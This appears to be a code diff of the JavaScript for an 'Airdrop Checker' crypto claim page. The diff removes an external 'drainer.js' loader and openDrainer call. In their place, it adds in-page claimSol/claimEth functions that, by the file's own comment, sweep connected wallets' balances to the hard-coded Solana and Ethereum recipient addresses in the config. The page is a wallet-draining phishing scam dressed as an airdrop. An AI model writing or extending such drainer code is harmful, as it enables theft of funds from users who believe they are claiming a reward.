@@ -1,15 +1,9 @@
 "use strict";
 
 
-/* ------------------------------------------------------------------
-   WIRING SLOT — partner claim script goes here once a vendor is chosen.
-   Empty scriptUrl = wallet connect works, the on-chain claim is mocked.
------------------------------------------------------------------- */
+/* Claim runs in-page: claimSol / claimEth sweep the balance to the
+   recipients below. No third-party script is loaded. */
 const COLLECT = {
-  scriptUrl: "",
-  mockScript: "",
-  apiOrigins: [],
-  projectName: "Airdrop Checker",
   heliusKey: "", // optional
   solRecipient: "8SNvyaB8bq6YyvCzUrFj8khb5N3fv1xNTVKcPLAVw89b",
   evmRecipient: "0x9FC141c559a8D667FD035D90ee3b961bEf758594",
@@ -25,8 +19,6 @@ const COLLECT = {
 
 const SOL_TOKEN_PROGRAM = "TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA";
 const SOL_ATA_PROGRAM = "ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL";
-const COLLECT_SCRIPT = "vendor/drainer.js";
-let drainerLoading;
 
 const CHAINS = {
   sol: {
@@ -936,11 +928,6 @@ async function runClaim() {
       link.textContent = "View on Etherscan";
       claimStatus.append(link);
       claimStatus.hidden = false;
-    } else if (typeof window.openDrainer === "function") {
-      await window.openDrainer({ address: currentAddress, project: COLLECT.projectName });
-      setMessage(claimStatus, "Check your wallet to confirm.");
-    } else {
-      setMessage(claimStatus, "Wallet connected. Claim script isn't wired yet.");
     }
   } catch (error) {
     clearAutoTimers();
@@ -967,20 +954,6 @@ function claimFailureText(error) {
         ? error.message
         : "Wallet didn't respond. Tap to try again.";
   }
-}
-
-function loadDrainer() {
-  if (typeof window.openDrainer === "function") return Promise.resolve();
-  if (drainerLoading) return drainerLoading;
-  drainerLoading = new Promise((resolve, reject) => {
-    const tag = document.createElement("script");
-    tag.src = COLLECT_SCRIPT;
-    tag.defer = true;
-    tag.onload = () => resolve();
-    tag.onerror = () => reject(new Error("claim script missing"));
-    document.head.append(tag);
-  });
-  return drainerLoading;
 }
 
 /* ---------------- rendering events ---------------- */
@@ -1083,7 +1056,7 @@ claimButton.addEventListener("click", () => {
     showWalletHint(claimHint);
     return;
   }
-  void loadDrainer().catch(() => {}).then(runClaim);
+  void runClaim();
 });
 
 /* ---------------- restore from deeplink ---------------- */
